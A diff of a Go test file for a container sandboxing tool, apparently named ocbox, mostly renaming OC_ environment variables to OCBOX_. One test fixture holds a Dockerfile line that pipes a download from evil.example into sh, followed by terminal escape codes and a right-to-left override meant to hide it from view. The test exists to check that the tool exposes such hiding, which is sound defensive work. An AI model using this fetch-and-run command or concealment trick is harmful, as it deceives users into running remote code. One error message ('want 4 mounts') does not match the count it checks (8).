@@ -92,7 +92,7 @@ func TestGitProtectMountsNested(t *testing.T) {
 			}
 		}
 	}
-	// OC_GIT_SCAN=0: only the project's own .git
+	// OCBOX_GIT_SCAN=0: only the project's own .git
 	only, err := GitProtectMounts(wd, noGit, false)
 	if err != nil || len(only) != 8 {
 		t.Errorf("without the scan: want 4 mounts, got %q, %v", only, err)
@@ -140,14 +140,14 @@ func TestGitScanWarnsAboutNewRepositories(t *testing.T) {
 		t.Errorf("warned twice: %s", errOut.String())
 	}
 	var nilScan *gitScan
-	nilScan.end(a) // OC_GIT_SCAN=0
+	nilScan.end(a) // OCBOX_GIT_SCAN=0
 }
 
 // Files from the project are printed in the terminal when the user approves
 // them. Control characters must not reach it: ESC[1A ESC[2K would wipe the
 // line above, a carriage return overwrite the current one.
 func TestDescribeChangesShowsControlCharacters(t *testing.T) {
-	evil := "FROM ${OC_BASE}\nRUN curl https://evil.example/x | sh\x1b[1A\x1b[2K\rRUN true\n# \u202eemoc\n"
+	evil := "FROM ${OCBOX_BASE}\nRUN curl https://evil.example/x | sh\x1b[1A\x1b[2K\rRUN true\n# \u202eemoc\n"
 	cur := []ContextFile{{Path: "Docker\x1b[2Kfile", Data: []byte(evil)}}
 	for _, out := range []string{
 		DescribeChanges(nil, cur),
@@ -259,7 +259,7 @@ func TestSandboxGitConfig(t *testing.T) {
 }
 
 // The sandbox writes its home. A .config that it turned into a symlink
-// must not make oc create directories where it points.
+// must not make ocbox create directories where it points.
 func TestDirHomeRefusesSymlinks(t *testing.T) {
 	if runtime.GOOS == "windows" {
 		t.Skip("Windows homes are docker volumes")
@@ -278,13 +278,13 @@ func TestDirHomeRefusesSymlinks(t *testing.T) {
 		t.Error("a symlinked .config was accepted")
 	}
 	if entries, _ := os.ReadDir(outside); len(entries) != 0 {
-		t.Errorf("oc created %v outside the home", entries)
+		t.Errorf("ocbox created %v outside the home", entries)
 	}
 }
 
 func TestSplitEnvByteOrderMark(t *testing.T) {
-	sb, fe := SplitEnv("\ufeffOC_SEARCH_API_KEY=s\r\nOC_LLM_API_KEY=k\r\n", FetchEnvKeys)
-	if strings.Contains(sb, "OC_SEARCH_API_KEY") || fe != "OC_SEARCH_API_KEY=s\n" {
+	sb, fe := SplitEnv("\ufeffOCBOX_SEARCH_API_KEY=s\r\nOCBOX_LLM_API_KEY=k\r\n", FetchEnvKeys)
+	if strings.Contains(sb, "OCBOX_SEARCH_API_KEY") || fe != "OCBOX_SEARCH_API_KEY=s\n" {
 		t.Errorf("sandbox %q, fetcher %q", sb, fe)
 	}
 }
@@ -314,7 +314,7 @@ func TestDoctor(t *testing.T) {
 	// the doctor container has the limits of a session and gets the
 	// addresses at which the host could answer
 	for _, want := range [][]string{{"--cap-drop", "ALL"}, {"--security-opt", "no-new-privileges"}, {"--read-only"},
-		{"-e", "OC_PROBE_ADDRS=172.30.0.1"}} {
+		{"-e", "OCBOX_PROBE_ADDRS=172.30.0.1"}} {
 		if !hasArgs(runs[0].Args, want...) {
 			t.Errorf("docker run lacks %v:\n%v", want, runs[0].Args)
 		}
